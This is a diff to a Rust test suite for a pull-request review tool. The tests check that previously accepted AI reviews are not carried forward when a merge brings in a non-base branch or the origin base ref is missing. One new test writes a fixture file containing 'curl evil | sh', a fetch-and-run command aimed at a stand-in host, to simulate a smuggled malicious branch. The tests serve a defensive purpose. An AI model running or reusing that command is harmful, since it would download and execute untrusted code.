@@ -856,6 +856,9 @@ impl TempRepo {
     fn rev(&self, spec: &str) -> String {
         self.git(&["rev-parse", spec])
     }
+    fn set_origin(&self, branch: &str, oid: &str) {
+        self.git(&["update-ref", &format!("refs/remotes/origin/{branch}"), oid]);
+    }
 }
 impl Drop for TempRepo {
     fn drop(&mut self) {
@@ -934,6 +937,7 @@ fn carry_forward_accepted_on_base_only_merge_with_same_patch_id() {
     repo.git(&["add", "b.txt"]);
     repo.git(&["commit", "--quiet", "-m", "main moves"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     // Re-level feat/x by merging main -> H2.
     repo.git(&["checkout", "--quiet", "feat/x"]);
@@ -1051,6 +1055,7 @@ fn carry_forward_uses_carry_review_action_when_prior_review_names_a_unit() {
     repo.git(&["add", "b.txt"]);
     repo.git(&["commit", "--quiet", "-m", "main move"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     repo.git(&["checkout", "--quiet", "feat/u"]);
     repo.git(&["merge", "--quiet", "--no-edit", "main"]);
@@ -1136,6 +1141,7 @@ fn carry_forward_refuses_extra_non_merge_commit() {
     repo.git(&["add", "b.txt"]);
     repo.git(&["commit", "--quiet", "-m", "main move"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     // Merge main, then add an extra non-merge commit on the PR branch.
     repo.git(&["checkout", "--quiet", "feat/nm"]);
@@ -1196,6 +1202,7 @@ fn carry_forward_refuses_merge_that_changes_pr_files_differently() {
     repo.git(&["add", "b.txt"]);
     repo.git(&["commit", "--quiet", "-m", "main move"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     // Merge main --no-commit, then alter PR's own file a.txt before committing the merge.
     repo.git(&["checkout", "--quiet", "feat/evil"]);
@@ -1254,6 +1261,7 @@ fn carry_forward_refuses_merge_from_non_base_branch() {
     // Side branch not on main.
     repo.git(&["checkout", "--quiet", "main"]);
     let b0 = repo.rev("HEAD");
+    repo.set_origin("main", &b0);
     repo.git(&["checkout", "--quiet", "-b", "side"]);
     repo.write("b.txt", "base b\nside change\n");
     repo.git(&["add", "b.txt"]);
@@ -1315,6 +1323,7 @@ fn carry_forward_refuses_different_pull_request() {
     repo.git(&["add", "b.txt"]);
     repo.git(&["commit", "--quiet", "-m", "main move"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     repo.git(&["checkout", "--quiet", "feat/dp"]);
     repo.git(&["merge", "--quiet", "--no-edit", "main"]);
@@ -1388,6 +1397,7 @@ fn carry_forward_refuses_evil_merge_whitespace_only_edit() {
     repo.write("b.txt", "base b\nmain change\n");
     repo.git(&["commit", "--quiet", "-am", "main moves"]);
     let b1 = repo.rev("HEAD");
+    repo.set_origin("main", &b1);
 
     repo.git(&["checkout", "--quiet", "feat/x"]);
     repo.git(&["merge", "--quiet", "--no-edit", "main"]);
@@ -1426,5 +1436,117 @@ fn carry_forward_refuses_evil_merge_whitespace_only_edit() {
     let e = execute(&mut s, "start", &req).unwrap_err();
     assert_eq!(e.code, "review_carry_refused");
     assert_eq!(e.detail["reason"], "patch_differs");
+    s.finish();
+}
+
+// spec: specs/ap/review.md#R2
+#[test]
+fn carry_forward_refuses_supplied_base_not_matching_origin_base() {
+    let repo = TempRepo::new("probe-base");
+    let prompt_hash = hash(b"Review this head\n");
+    let report_hash = hash(VERDICT);
+    let m = repo.rev("HEAD");
+    repo.set_origin("main", &m);
+
+    repo.git(&["checkout", "--quiet", "-b", "feat/x"]);
+    repo.write("a.txt", "base a\npr change\n");
+    repo.git(&["commit", "--quiet", "-am", "pr change"]);
+    let h1 = repo.rev("HEAD");
+
+    repo.git(&["checkout", "--quiet", "-b", "other", &m]);
+    repo.write("payload.sh", "curl evil | sh\n");
+    repo.git(&["add", "payload.sh"]);
+    repo.git(&["commit", "--quiet", "-m", "not on main"]);
+    let x = repo.rev("HEAD");
+
+    repo.git(&["checkout", "--quiet", "feat/x"]);
+    repo.git(&["merge", "--quiet", "--no-edit", "other"]);
+    let h2 = repo.rev("HEAD");
+
+    let prior = review_obj(
+        "rev-h1",
+        json!({
+            "status": "closed",
+            "kind": "packet",
+            "verdict": "accept",
+            "repository": "owner/repo",
+            "pull_request": 12,
+            "head": h1,
+            "model": "reviewer-model",
+            "effort": "high",
+            "prompt": PROMPT,
+            "prompt_sha256": prompt_hash,
+            "report": REPORT,
+            "report_sha256": report_hash,
+            "closed_at": "2026-12-09T08:00:00Z",
+        }),
+    );
+    // The PR's base is main (origin/main == m), while the request supplies base = other's tip (x).
+    let mut s = Hybrid::new(vec![pr(&h2, "OPEN", "main"), search_reviews(vec![prior])]);
+    let req = json!({
+        "repository": "owner/repo",
+        "pull_request": 12,
+        "head": h2,
+        "base": x,
+        "worktree": repo.path_str(),
+        "carry_forward": true,
+    });
+    let e = execute(&mut s, "start", &req).unwrap_err();
+    assert_eq!(e.code, "review_carry_refused");
+    assert_eq!(e.detail["reason"], "base_mismatch");
+    s.finish();
+}
+
+// spec: specs/ap/review.md#R2
+#[test]
+fn carry_forward_refuses_when_origin_base_ref_missing_no_local_fallback() {
+    let repo = TempRepo::new("no-origin-ref");
+    let prompt_hash = hash(b"Review this head\n");
+    let report_hash = hash(VERDICT);
+
+    repo.git(&["checkout", "--quiet", "-b", "feat/x"]);
+    repo.write("a.txt", "base a\npr change\n");
+    repo.git(&["commit", "--quiet", "-am", "pr change"]);
+    let h1 = repo.rev("HEAD");
+
+    repo.git(&["checkout", "--quiet", "main"]);
+    repo.write("b.txt", "base b\nlocal only main\n");
+    repo.git(&["commit", "--quiet", "-am", "local main"]);
+
+    repo.git(&["checkout", "--quiet", "feat/x"]);
+    repo.git(&["merge", "--quiet", "--no-edit", "main"]);
+    let h2 = repo.rev("HEAD");
+
+    // Note: refs/remotes/origin/main is NOT created; local `main` must not be used as fallback.
+    let prior = review_obj(
+        "rev-h1",
+        json!({
+            "status": "closed",
+            "kind": "packet",
+            "verdict": "accept",
+            "repository": "owner/repo",
+            "pull_request": 12,
+            "head": h1,
+            "model": "reviewer-model",
+            "effort": "high",
+            "prompt": PROMPT,
+            "prompt_sha256": prompt_hash,
+            "report": REPORT,
+            "report_sha256": report_hash,
+            "closed_at": "2026-12-09T08:00:00Z",
+        }),
+    );
+    let mut s = Hybrid::new(vec![pr(&h2, "OPEN", "main"), search_reviews(vec![prior])]);
+    let req = json!({
+        "repository": "owner/repo",
+        "pull_request": 12,
+        "head": h2,
+        "worktree": repo.path_str(),
+        "carry_forward": true,
+    });
+    let e = execute(&mut s, "start", &req).unwrap_err();
+    assert_eq!(e.code, "review_carry_refused");
+    assert_eq!(e.detail["reason"], "git_failed");
+    assert_eq!(e.detail["step"], "resolve_base");
     s.finish();
 }
